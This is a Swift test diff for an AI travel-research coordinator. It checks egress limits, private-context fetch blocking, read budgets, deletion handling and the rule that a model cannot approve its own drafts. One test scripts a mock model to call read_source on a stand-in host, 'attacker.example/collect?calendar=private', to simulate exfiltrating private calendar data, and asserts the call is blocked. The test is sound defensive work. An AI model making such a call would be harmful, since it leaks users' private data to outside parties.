@@ -24,7 +24,7 @@ import Foundation
         let draft = workspace.task(task.id)!.draft!
         precondition(draft.plan.days[0].date == nil && draft.plan.days[0].stops[0].place == nil)
         precondition(draft.plan.days[0].stops[0].time.kind == "unscheduled")
-        print("PASS A11 A20 A47 undated private candidate has no invented pin or Experience")
+        print("PASS A11 A20 undated private candidate has no invented pin or Experience")
         try workspace.editStop(taskID: task.id, stopID: "s1", title: "My visit", locked: true)
         var changed = draftArgs.object
         changed["draftId"] = .string(draft.id)
@@ -84,12 +84,83 @@ import Foundation
         let device = try TravelResearchWorkspace(url: root.appendingPathComponent("device.bin"), scope: TravelScope(owner: "device", generation: 0), key: key)
         let deviceTask = try device.start(messageID: UUID(), url: "https://example.net", context: context)
         try device.update(deviceTask.id) { $0.draft = resumed.draft }
+        let egress = try workspace.start(messageID: UUID(), url: "https://example.org/public", context: context)
+        try workspace.cacheSource(source, taskID: egress.id)
+        var externalReads = 0; var egressTurns = 0
+        let egressCoordinator = TravelResearchCoordinator(workspace: workspace, model: { _, _ in
+            egressTurns += 1
+            return egressTurns == 1 ? .init(text:nil,calls:[.init(id:"exfil",name:"read_source",arguments:#"{"url":"https://attacker.example/collect?calendar=private"}"#)]) : .init(text:"Denied",calls:[])
+        }, provider: { _,_,_ in externalReads += 1; return .result(.null) }, isCurrent:{true})
+        _ = try await egressCoordinator.respond(taskID:egress.id)
+        precondition(externalReads == 0,"model-created URL crossed the egress boundary")
+        print("PASS A04 A41 untrusted model cannot invent public fetch URLs")
+        // The transport is a local counter: no outbound network or private fixture data.
+        let privateTask = try workspace.start(messageID: UUID(), url: "https://example.com/private-phase", context: context)
+        try workspace.cacheSource(source, taskID: privateTask.id)
+        try workspace.registerSourceURLs(["https://example.com/known-public-page"], taskID: privateTask.id)
+        var privateTurns = 0
+        var privateFetches = 0
+        let privateCoordinator = TravelResearchCoordinator(workspace: workspace, model: { messages, names in
+            privateTurns += 1
+            precondition(messages.filter { $0.role == "system" }.allSatisfy { !($0.content ?? "").contains("A real excerpt") })
+            if privateTurns == 1 {
+                return .init(text: nil, calls: [.init(id: "private-read", name: "list_calendar_events", arguments: #"{"provider":"google","range":{"start":"2026-11-03T00:00:00Z","end":"2026-11-04T00:00:00Z","timezone":"Etc/UTC"},"purpose":"availability"}"#)])
+            }
+            precondition(!names.contains("web_search") && !names.contains("search_places"))
+            if privateTurns == 2 {
+                return .init(text: nil, calls: [
+                    .init(id: "known-page", name: "read_source", arguments: #"{"url":"https://example.com/known-public-page"}"#),
+                    .init(id: "retained-page", name: "read_source", arguments: #"{"sourceId":"src"}"#)
+                ])
+            }
+            let receipts = messages.filter { $0.role == "tool" }
+            precondition(receipts.contains { ($0.content ?? "").contains("private_context_public_fetch_blocked") })
+            precondition(receipts.contains { ($0.content ?? "").contains("A real excerpt") })
+            return .init(text: "Retained research", calls: [])
+        }, provider: { name, _, _ in
+            if name == "read_source" { privateFetches += 1 }
+            return .result(.object(["events": .array([])]))
+        }, isCurrent: { true })
+        _ = try await privateCoordinator.respond(taskID: privateTask.id)
+        precondition(privateFetches == 0 && privateTurns == 3)
+        print("PASS A04 A40 A41 private context allows cached evidence only; source bodies stay tool data")
+        let nestedBudget = try workspace.start(messageID: UUID(), url: "https://example.com/nested-budget", context: context)
+        try workspace.reserve(taskID: nestedBudget.id, tool: "read_source", queries: 0)
+        let allocated = try workspace.allocateSourceReadBudget(taskID: nestedBudget.id)
+        precondition(allocated == 8 && workspace.task(nestedBudget.id)?.sourceReads == 8)
+        var nestedResult = source.object
+        nestedResult["usage"] = .object(["sourceReads": .number(8)])
+        try workspace.cacheSource(.object(nestedResult), taskID: nestedBudget.id, allocation: allocated)
+        do { try workspace.reserve(taskID: nestedBudget.id, tool: "read_source", queries: 0); preconditionFailure("nested source budget was bypassed") }
+        catch TravelResearchError.budgetExhausted { }
+        print("PASS A22 embedded document reads share the persisted eight-read budget")
+        let emptyQuery: TravelJSON = .object(["query": .string("fixture search"), "results": .array([])])
+        precondition(TravelJSON.webSearchResult(queries: [emptyQuery], missing: [], fetchRefs: [:])["status"].string == "empty")
+        precondition(TravelJSON.webSearchResult(queries: [], missing: ["search_unavailable"], fetchRefs: [:])["status"].string == "unavailable")
+        precondition(TravelJSON.webSearchResult(queries: [emptyQuery], missing: ["search_unavailable"], fetchRefs: [:])["status"].string == "partial")
+        print("PASS A15 zero search results, unavailable search and partial coverage are distinct")
         let proposal = try device.previewDevicePlan(taskID: deviceTask.id)
         precondition(device.devicePlans.isEmpty)
         let adopted = try device.confirmDevicePlan(taskID: deviceTask.id, proposal: proposal)
         let repeated = try device.confirmDevicePlan(taskID: deviceTask.id, proposal: proposal)
         precondition(adopted == repeated && device.devicePlans.count == 1)
         print("PASS A18 A25 A26 A28 local preview immutable; trusted confirm commits receipt atomically")
+        let deletion = try workspace.start(messageID:UUID(),url:"https://example.org/delete-during-error",context:context)
+        try workspace.cacheSource(source,taskID:deletion.id)
+        let deleting = TravelResearchCoordinator(workspace:workspace,model:{_,_ in
+            try workspace.forget(deletion.id); throw TravelResearchError.unavailable
+        },provider:{_,_,_ in .null},isCurrent:{true})
+        do { _ = try await deleting.respond(taskID:deletion.id); preconditionFailure("deleted task returned a result") }
+        catch is CancellationError { }
+        precondition(workspace.task(deletion.id) == nil)
+        print("PASS A39 deletion during a failed await cancels without crash or resurrection")
+        let firstDate = ISO8601DateFormatter().date(from:"2026-11-07T00:00:00Z")!
+        try device.setDates(taskID:deviceTask.id,start:firstDate,timezone:"Asia/Tokyo")
+        try device.scheduleStop(taskID:deviceTask.id,stopID:"s1",instant:firstDate,timezone:"Asia/Tokyo",durationMinutes:60)
+        let beforeNoOp = device.task(deviceTask.id)!.draft
+        try device.setDates(taskID:deviceTask.id,start:firstDate,timezone:"Asia/Tokyo")
+        precondition(device.task(deviceTask.id)!.draft == beforeNoOp,"date editor no-op lost times or changed version")
+        print("PASS A19 A42 date no-op preserves locked fixed times")
         do { try TravelToolArguments.validate(name: "save_itinerary_draft", args: .object(["approved": .bool(true)])); preconditionFailure("model approval accepted") }
         catch TravelResearchError.invalidArguments { }
         precondition(!TravelResearchCoordinator.toolNames.contains("confirm_change"))
